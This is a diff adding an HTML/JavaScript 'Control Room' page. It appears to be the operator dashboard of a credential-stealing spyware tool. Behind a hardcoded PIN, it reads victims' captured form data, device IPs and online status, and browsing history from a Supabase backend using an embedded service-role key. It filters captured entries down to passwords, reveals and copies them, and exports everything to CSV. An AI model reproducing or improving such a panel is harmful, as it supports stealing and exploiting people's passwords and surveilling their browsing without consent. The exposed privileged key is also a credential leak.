@@ -1,0 +1,548 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Operation Center | Live Control</title>
+
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <script src="https://unpkg.com/@supabase/supabase-js@2"></script>
+
+    <style>
+        :root {
+            --bg-color: #0b1121;
+            --surface: #1e293b;
+            --surface-hover: #334155;
+            --primary: #3b82f6;
+            --primary-glow: rgba(59, 130, 246, 0.5);
+            --danger: #ef4444;
+            --success: #10b981;
+            --text-main: #f8fafc;
+            --text-muted: #94a3b8;
+            --border: rgba(255, 255, 255, 0.1);
+        }
+
+        body {
+            font-family: 'Cairo', sans-serif;
+            background-color: var(--bg-color);
+            background-image: radial-gradient(circle at 50% 0%, #1e293b 0%, transparent 70%);
+            color: var(--text-main);
+            margin: 0;
+            min-height: 100vh;
+        }
+
+        ::-webkit-scrollbar { width: 8px; }
+        ::-webkit-scrollbar-track { background: var(--bg-color); }
+        ::-webkit-scrollbar-thumb { background: var(--surface-hover); border-radius: 4px; }
+
+        #lock-screen {
+            position: fixed; inset: 0;
+            background: rgba(11, 17, 33, 0.9);
+            backdrop-filter: blur(10px);
+            display: flex; justify-content: center; align-items: center;
+            z-index: 1000;
+        }
+        .login-box {
+            background: rgba(30, 41, 59, 0.7);
+            padding: 40px; border-radius: 24px;
+            border: 1px solid var(--border);
+            box-shadow: 0 0 40px rgba(0,0,0,0.5);
+            text-align: center; width: 320px;
+        }
+        .login-box h3 { margin-top: 0; color: var(--primary); font-weight: 900; letter-spacing: 1px; }
+        .pin-display {
+            height: 60px; background: rgba(0,0,0,0.3); border-radius: 12px;
+            margin-bottom: 25px; display: flex; align-items: center; justify-content: center;
+            font-size: 2.5rem; letter-spacing: 15px; color: var(--primary);
+            border: 1px solid var(--border);
+        }
+        .keypad { display: grid; grid-template-columns: repeat(3, 1fr); gap: 15px; }
+        .key {
+            aspect-ratio: 1; border-radius: 50%; border: 1px solid var(--border);
+            background: var(--surface); color: var(--text-main); font-size: 1.2rem;
+            font-weight: 700; cursor: pointer; transition: all 0.2s ease;
+        }
+        .key:hover { background: var(--surface-hover); box-shadow: 0 0 15px var(--primary-glow); border-color: var(--primary); }
+        .key:active { transform: scale(0.9); }
+        .key.action { background: var(--primary); border: none; }
+        .key.action:hover { background: #2563eb; }
+        .key.clear { background: var(--danger); border: none; }
+
+        #main-app { display: none; padding-bottom: 80px; }
+        
+        header {
+            padding: 20px; text-align: center; border-bottom: 1px solid var(--border);
+            background: rgba(30, 41, 59, 0.8); backdrop-filter: blur(10px);
+            position: sticky; top: 0; z-index: 100;
+        }
+        .header-title {
+            display: flex; justify-content: center; align-items: center; gap: 15px; margin-bottom: 15px;
+        }
+        .header-title h2 { margin: 0; font-weight: 900; }
+        .header-actions { display: flex; justify-content: center; gap: 10px; margin-bottom: 10px; }
+        
+        .btn-main {
+            background: var(--surface); border: 1px solid var(--border); color: var(--text-main);
+            padding: 8px 15px; border-radius: 8px; cursor: pointer; font-family: 'Cairo';
+            transition: 0.3s; display: flex; align-items: center; gap: 8px; font-weight: 600;
+        }
+        .btn-main:hover { background: var(--primary); border-color: var(--primary); box-shadow: 0 0 10px var(--primary-glow);}
+        .btn-export { border-color: var(--success); color: var(--success); }
+        .btn-export:hover { background: var(--success); color: white; border-color: var(--success); }
+
+        .stat-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 15px; max-width: 900px; margin: auto; }
+        .stat-card {
+            background: rgba(255, 255, 255, 0.03); border: 1px solid var(--border);
+            padding: 15px; border-radius: 16px; display: flex; flex-direction: column; gap: 5px;
+            align-items: center; justify-content: center;
+        }
+        .stat-card span { color: var(--text-muted); font-size: 0.9rem; font-weight: 600; }
+        .stat-card div { font-size: 1.8rem; font-weight: 900; color: var(--primary); }
+
+        .container { max-width: 900px; margin: 20px auto; padding: 0 15px; }
+
+        .search-container {
+            display: flex; gap: 15px; margin-bottom: 20px; align-items: center;
+            background: var(--surface); padding: 10px 20px; border-radius: 16px; border: 1px solid var(--border);
+        }
+        .search-container i { color: var(--text-muted); }
+        .search-container input[type="text"] {
+            flex: 1; background: transparent; border: none; color: var(--text-main);
+            font-size: 1rem; font-family: 'Cairo'; outline: none;
+        }
+        .search-container input::placeholder { color: var(--text-muted); }
+        .checkbox-wrapper { display: flex; align-items: center; gap: 8px; cursor: pointer; color: var(--text-muted); font-size: 0.9rem;}
+
+        .card {
+            background: rgba(30, 41, 59, 0.5); border: 1px solid var(--border);
+            padding: 20px; border-radius: 16px; margin-bottom: 15px;
+            transition: transform 0.2s, box-shadow 0.2s;
+        }
+        .card:hover { border-color: rgba(59, 130, 246, 0.3); box-shadow: 0 5px 20px rgba(0,0,0,0.3); }
+        
+        .card-header { display: flex; justify-content: space-between; align-items: flex-start; margin-bottom: 15px; border-bottom: 1px solid var(--border); padding-bottom: 10px;}
+        .device-info { display: flex; align-items: center; gap: 10px; }
+        .device-info h4 { margin: 0; color: var(--text-main); font-size: 1.1rem; }
+        .device-info small { color: var(--text-muted); font-size: 0.8rem; }
+        
+        .icon-btn {
+            background: transparent; border: none; color: var(--text-muted);
+            cursor: pointer; padding: 8px; border-radius: 6px; transition: 0.2s;
+        }
+        .icon-btn:hover { color: var(--primary); background: rgba(59, 130, 246, 0.1); }
+
+        .status-dot { width: 10px; height: 10px; border-radius: 50%; display: inline-block; background: var(--text-muted); }
+        .status-dot.online { background: var(--success); box-shadow: 0 0 10px var(--success); animation: pulse 2s infinite; }
+        @keyframes pulse { 0% { opacity: 1; } 50% { opacity: 0.5; } 100% { opacity: 1; } }
+
+        .url-box { 
+            color: var(--primary); font-size: 0.9rem; margin-bottom: 15px; direction: ltr; 
+            text-align: left; background: rgba(0,0,0,0.2); padding: 10px; border-radius: 8px; 
+            word-break: break-all; border-right: 3px solid var(--primary);
+        }
+
+        .data-box {
+            background: rgba(0,0,0,0.2); border: 1px solid var(--border);
+            padding: 12px; border-radius: 10px; margin-bottom: 8px;
+            display: flex; justify-content: space-between; align-items: center;
+        }
+        .data-box span { color: var(--text-muted); font-size: 0.85rem; font-weight: 600;}
+        .data-box b { color: var(--text-main); font-size: 0.95rem; margin-right: 10px; letter-spacing: 1px; font-family: monospace; }
+        .actions { display: flex; gap: 10px; }
+
+        #toast-container {
+            position: fixed; bottom: 100px; right: 20px; z-index: 2000;
+            display: flex; flex-direction: column; gap: 10px;
+        }
+        .toast {
+            background: var(--surface); color: white; padding: 12px 20px;
+            border-radius: 12px; border-left: 4px solid var(--primary);
+            box-shadow: 0 5px 15px rgba(0,0,0,0.3);
+            animation: slideIn 0.3s ease-out; display: flex; align-items: center; gap: 10px;
+        }
+        @keyframes slideIn { from { transform: translateX(100%); opacity: 0; } to { transform: translateX(0); opacity: 1; } }
+
+        .modal-overlay {
+            position: fixed; inset: 0; background: rgba(0,0,0,0.7);
+            display: none; justify-content: center; align-items: center; z-index: 1500;
+            backdrop-filter: blur(5px);
+        }
+        .modal {
+            background: var(--surface); width: 90%; max-width: 400px;
+            padding: 25px; border-radius: 20px; border: 1px solid var(--border);
+        }
+        .modal h3 { margin-top: 0; }
+        .modal input {
+            width: 100%; background: var(--bg-color); border: 1px solid var(--border);
+            padding: 12px; border-radius: 10px; color: white; margin: 15px 0;
+            font-family: 'Cairo'; box-sizing: border-box;
+        }
+        .modal-btns { display: flex; gap: 10px; justify-content: flex-end; }
+
+        nav {
+            position: fixed; bottom: 20px; left: 50%; transform: translateX(-50%);
+            display: flex; gap: 10px; background: rgba(30, 41, 59, 0.9);
+            padding: 10px 20px; border-radius: 30px; box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+            border: 1px solid var(--border); backdrop-filter: blur(10px); z-index: 100;
+        }
+        .nav-btn {
+            background: transparent; border: none; color: var(--text-muted);
+            padding: 10px 20px; border-radius: 20px; cursor: pointer;
+            font-family: 'Cairo'; font-weight: 600; font-size: 0.95rem;
+            transition: 0.3s; display: flex; align-items: center; gap: 8px;
+        }
+        .nav-btn:hover { color: var(--text-main); background: rgba(255,255,255,0.05); }
+        .nav-btn.active { background: var(--primary); color: white; box-shadow: 0 0 15px var(--primary-glow); }
+
+        .hidden { display: none !important; }
+        
+        .loader {
+            width: 40px; height: 40px; border: 4px solid var(--surface);
+            border-top: 4px solid var(--primary); border-radius: 50%;
+            animation: spin 1s linear infinite; margin: 40px auto;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        
+        .empty-state { text-align: center; color: var(--text-muted); padding: 40px; font-size: 1.1rem; }
+    </style>
+</head>
+
+<body>
+
+    <div id="toast-container"></div>
+
+    <div id="modal-overlay" class="modal-overlay">
+        <div class="modal">
+            <h3 id="modal-title">Edit Name</h3>
+            <input type="text" id="modal-input" placeholder="Enter text here...">
+            <div class="modal-btns">
+                <button class="btn-main" onclick="closeModal()">Cancel</button>
+                <button class="btn-main" style="background: var(--primary);" id="modal-confirm">Save</button>
+            </div>
+        </div>
+    </div>
+
+    <div id="lock-screen">
+        <div class="login-box">
+            <h3><i class="fa-solid fa-shield-halved"></i> Control System</h3>
+            <div id="pin" class="pin-display"></div>
+            <div class="keypad">
+                <button class="key" onclick="press('1')">1</button>
+                <button class="key" onclick="press('2')">2</button>
+                <button class="key" onclick="press('3')">3</button>
+                <button class="key" onclick="press('4')">4</button>
+                <button class="key" onclick="press('5')">5</button>
+                <button class="key" onclick="press('6')">6</button>
+                <button class="key" onclick="press('7')">7</button>
+                <button class="key" onclick="press('8')">8</button>
+                <button class="key" onclick="press('9')">9</button>
+                <button class="key clear" onclick="cls()"><i class="fa-solid fa-delete-left"></i></button>
+                <button class="key" onclick="press('0')">0</button>
+                <button class="key action" onclick="login()"><i class="fa-solid fa-unlock"></i></button>
+            </div>
+        </div>
+    </div>
+
+    <div id="main-app">
+        <header>
+            <div class="header-title">
+                <h2><i class="fa-solid fa-satellite-dish"></i> Control Room</h2>
+            </div>
+            <div class="header-actions">
+                <button class="btn-main" onclick="refreshData()">
+                    <i class="fa-solid fa-rotate-right" id="refresh-icon"></i> Refresh
+                </button>
+                <button class="btn-main btn-export" onclick="exportToCSV()">
+                    <i class="fa-solid fa-file-csv"></i> Export Data
+                </button>
+            </div>
+            <div class="stat-grid">
+                <div class="stat-card">
+                    <span><i class="fa-solid fa-desktop"></i> Devices</span>
+                    <div id="dev">0</div>
+                </div>
+                <div class="stat-card">
+                    <span><i class="fa-solid fa-wifi"></i> Online Now</span>
+                    <div id="on">0</div>
+                </div>
+                <div class="stat-card">
+                    <span><i class="fa-solid fa-database"></i> Total Logs</span>
+                    <div id="logs">0</div>
+                </div>
+            </div>
+        </header>
+
+        <div class="container">
+            <div class="search-container" id="search-section">
+                <i class="fa-solid fa-magnifying-glass"></i>
+                <input type="text" id="search" placeholder="Search logs..." oninput="renderLogs()">
+                <label class="checkbox-wrapper">
+                    <input type="checkbox" id="onlyPass" onchange="renderLogs()"> 
+                    Passwords only <i class="fa-solid fa-key" style="color: var(--primary);"></i>
+                </label>
+            </div>
+
+            <div id="logs-list"><div class="loader"></div></div>
+            <div id="devices-list" class="hidden"><div class="loader"></div></div>
+            <div id="history-list" class="hidden"><div class="loader"></div></div>
+        </div>
+
+        <nav>
+            <button class="nav-btn active" onclick="tab('logs', this)">
+                <i class="fa-solid fa-list-check"></i> Data
+            </button>
+            <button class="nav-btn" onclick="tab('devices', this)">
+                <i class="fa-solid fa-laptop-code"></i> Devices
+            </button>
+            <button class="nav-btn" onclick="tab('history', this)">
+                <i class="fa-solid fa-clock-rotate-left"></i> History
+            </button>
+        </nav>
+    </div>
+
+    <script>
+        const ADMIN_PIN = "509";
+        const db = supabase.createClient(
+            "https://jrksqodnaggkybzotlzd.supabase.co",
+            "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJzdXBhYmFzZSIsInJlZiI6Impya3Nxb2RuYWdna3liem90bHpkIiwicm9sZSI6InNlcnZpY2Vfcm9sZSIsImlhdCI6MTc3MzAwNTAyOCwiZXhwIjoyMDg4NTgxMDI4fQ.shrHSgTwPbb6iokdlDKCRGjIfx3ZMAewVdbkURj0TJ0"
+        );
+
+        let pin = "";
+        let deviceMap = {};
+        let logsData = [];
+
+        function showToast(msg, type = "info") {
+            const container = document.getElementById("toast-container");
+            const toast = document.createElement("div");
+            toast.className = "toast";
+            toast.style.borderLeftColor = type === "success" ? "var(--success)" : type === "danger" ? "var(--danger)" : "var(--primary)";
+            toast.innerHTML = `<i class="fa-solid ${type === 'success' ? 'fa-check-circle' : 'fa-info-circle'}"></i> ${msg}`;
+            container.appendChild(toast);
+            setTimeout(() => { toast.style.opacity = "0"; setTimeout(() => toast.remove(), 500); }, 3000);
+        }
+
+        function openModal(title, currentVal, callback) {
+            const overlay = document.getElementById("modal-overlay");
+            const input = document.getElementById("modal-input");
+            document.getElementById("modal-title").innerText = title;
+            input.value = currentVal;
+            overlay.style.display = "flex";
+            document.getElementById("modal-confirm").onclick = () => {
+                callback(input.value);
+                closeModal();
+            };
+        }
+        function closeModal() { document.getElementById("modal-overlay").style.display = "none"; }
+
+        function exportToCSV() {
+            if (logsData.length === 0) {
+                showToast("No data to export", "danger");
+                return;
+            }
+            let csvContent = "\uFEFF"; 
+            csvContent += "Device,Time,URL,Data\n";
+            
+            logsData.forEach(l => {
+                const device = l.nume || deviceMap[l.ip_address] || 'Unknown Device';
+                const time = new Date(l.created_at).toLocaleString('en-US');
+                const captured = JSON.stringify(l.captured_data).replace(/"/g, '""');
+                csvContent += `"${device}","${time}","${l.url || ''}","${captured}"\n`;
+            });
+
+            const blob = new Blob([csvContent], { type: 'text/csv;charset=utf-8;' });
+            const link = document.createElement("a");
+            const url = URL.createObjectURL(blob);
+            link.setAttribute("href", url);
+            link.setAttribute("download", `logs_export_${new Date().toLocaleDateString()}.csv`);
+            link.style.visibility = 'hidden';
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+            showToast("Download started", "success");
+        }
+
+        function press(n) { if (pin.length < 6) { pin += n; updateDisplay(); } }
+        function cls() { pin = ""; updateDisplay(); }
+        function updateDisplay() { document.getElementById("pin").innerText = "•".repeat(pin.length); }
+
+        function login() {
+            if (pin === ADMIN_PIN) {
+                localStorage.setItem("auth", "1");
+                openApp();
+                showToast("Welcome Jabr, Login successful", "success");
+            } else {
+                cls();
+                showToast("Invalid PIN", "danger");
+                let pinDisplay = document.getElementById("pin");
+                pinDisplay.style.borderColor = "var(--danger)";
+                setTimeout(() => pinDisplay.style.borderColor = "var(--border)", 500);
+            }
+        }
+
+        function openApp() {
+            document.getElementById("lock-screen").style.display = "none";
+            document.getElementById("main-app").style.display = "block";
+            refreshData();
+        }
+
+        window.onload = () => { if (localStorage.getItem("auth") === "1") openApp(); }
+
+        function tab(t, btn) {
+            document.getElementById('logs-list').classList.add('hidden');
+            document.getElementById('devices-list').classList.add('hidden');
+            document.getElementById('history-list').classList.add('hidden');
+            document.getElementById(t + "-list").classList.remove('hidden');
+            document.querySelectorAll('.nav-btn').forEach(e => e.classList.remove('active'));
+            btn.classList.add('active');
+            document.getElementById('search-section').style.display = t === 'logs' ? 'flex' : 'none';
+        }
+
+        async function refreshData() {
+            let icon = document.getElementById('refresh-icon');
+            icon.classList.add('fa-spin');
+            await loadLogs();
+            await loadHistory();
+            icon.classList.remove('fa-spin');
+            showToast("Data refreshed", "info");
+        }
+
+        async function loadDevices() {
+            deviceMap = {};
+            const { data } = await db.from('devices').select('*');
+            let on = 0;
+            if (data && data.length > 0) {
+                document.getElementById("devices-list").innerHTML = data.map(d => {
+                    let online = (Date.now() - new Date(d.last_seen)) / 1000 < 10;
+                    if (online) on++;
+                    let displayName = d.device_name || ("Unnamed Device - " + d.device_id.slice(0, 4));
+                    deviceMap[d.ip_address] = displayName;
+                    return `
+                    <div class="card">
+                        <div class="card-header" style="border:none; margin:0; padding:0;">
+                            <div class="device-info">
+                                <span class="status-dot ${online ? 'online' : ''}"></span>
+                                <div>
+                                    <h4>${displayName}</h4>
+                                    <small><i class="fa-solid fa-location-dot"></i> ${d.ip_address}</small>
+                                </div>
+                            </div>
+                            <button class="icon-btn" onclick="renameDevice('${d.device_id}','${displayName}')">
+                                <i class="fa-solid fa-pen"></i>
+                            </button>
+                        </div>
+                    </div>`;
+                }).join('');
+                document.getElementById("dev").innerText = data.length;
+                document.getElementById("on").innerText = on;
+            }
+        }
+
+        async function renameDevice(id, currentName) {
+            openModal("Change Device Name", currentName, async (newName) => {
+                if (!newName) return;
+                await db.from('devices').update({ device_name: newName }).eq('device_id', id);
+                await db.from('user_logs').update({ nume: newName }).eq('device_id', id);
+                refreshData();
+                showToast("Device name updated", "success");
+            });
+        }
+
+        async function loadLogs() {
+            const { data } = await db.from('user_logs').select('*').order('created_at', { ascending: false });
+            if (data) {
+                logsData = data;
+                document.getElementById("logs").innerText = data.length;
+                renderLogs();
+            }
+        }
+
+        function renderLogs() {
+            const search = document.getElementById("search").value.toLowerCase();
+            const onlyPass = document.getElementById("onlyPass").checked;
+            const filtered = logsData.filter(l => {
+                const txt = JSON.stringify(l).toLowerCase();
+                const dataObj = l.captured_data || {};
+                if (search && !txt.includes(search)) return false;
+                if (onlyPass) return dataObj.password || dataObj.pass || dataObj.pwd;
+                return true;
+            });
+
+            if (filtered.length === 0) {
+                document.getElementById("logs-list").innerHTML = '<div class="empty-state">No matching logs found</div>';
+                return;
+            }
+
+            document.getElementById("logs-list").innerHTML = filtered.map((l, i) => {
+                const device = l.nume || deviceMap[l.ip_address] || 'Unknown Device';
+                const time = new Date(l.created_at).toLocaleString('en-US');
+                const dataObj = l.captured_data || {};
+                let dataHtml = Object.entries(dataObj).map(([k, v]) => {
+                    let isPass = k.toLowerCase().includes('pass') || k.toLowerCase().includes('pwd');
+                    return `
+                    <div class="data-box">
+                        <span>${k}</span>
+                        <div>
+                            <b id="v-${i}-${k}">${isPass ? '••••••••' : v}</b>
+                            <div class="actions" style="display:inline-flex;">
+                                ${isPass ? `<button class="icon-btn" onclick="togglePass('v-${i}-${k}','${v}')"><i class="fa-solid fa-eye"></i></button>` : ''}
+                                <button class="icon-btn" onclick="copyText('${v}')"><i class="fa-regular fa-copy"></i></button>
+                            </div>
+                        </div>
+                    </div>`;
+                }).join('');
+
+                return `
+                <div class="card">
+                    <div class="card-header">
+                        <div class="device-info">
+                            <div>
+                                <h4><i class="fa-solid fa-user-secret"></i> ${device}</h4>
+                                <small><i class="fa-regular fa-clock"></i> ${time}</small>
+                            </div>
+                        </div>
+                        <button class="icon-btn" onclick="renameLog('${l.id}','${l.nume || ""}')">
+                            <i class="fa-solid fa-tag"></i>
+                        </button>
+                    </div>
+                    ${l.url ? `<div class="url-box"><i class="fa-solid fa-link"></i> ${l.url}</div>` : ''}
+                    ${dataHtml}
+                </div>`;
+            }).join('');
+        }
+
+        async function renameLog(id, currentNote) {
+            openModal("Add note to log", currentNote, async (newNote) => {
+                await db.from('user_logs').update({ nume: newNote }).eq('id', id);
+                refreshData();
+                showToast("Log note updated", "success");
+            });
+        }
+
+        function togglePass(id, val) {
+            let el = document.getElementById(id);
+            el.innerText = el.innerText === '••••••••' ? val : '••••••••';
+        }
+
+        function copyText(t) {
+            navigator.clipboard.writeText(t);
+            showToast("Text copied to clipboard", "success");
+        }
+
+        async function loadHistory() {
+            const { data } = await db.from('browsing_history').select('*').order('created_at', { ascending: false }).limit(50);
+            if (data && data.length > 0) {
+                document.getElementById("history-list").innerHTML = data.map(h => {
+                    const time = new Date(h.created_at).toLocaleString('en-US');
+                    return `
+                    <div class="card" style="padding: 15px;">
+                        <h4 style="margin: 0 0 10px 0; color: var(--text-main);"><i class="fa-solid fa-globe"></i> ${h.title || 'Visited Site'}</h4>
+                        <div class="url-box" style="margin-bottom: 5px;">${h.url}</div>
+                        <small style="color: var(--text-muted);"><i class="fa-regular fa-clock"></i> ${time}</small>
+                    </div>`;
+                }).join('');
+            }
+        }
+    </script>
+</body>
+</html>
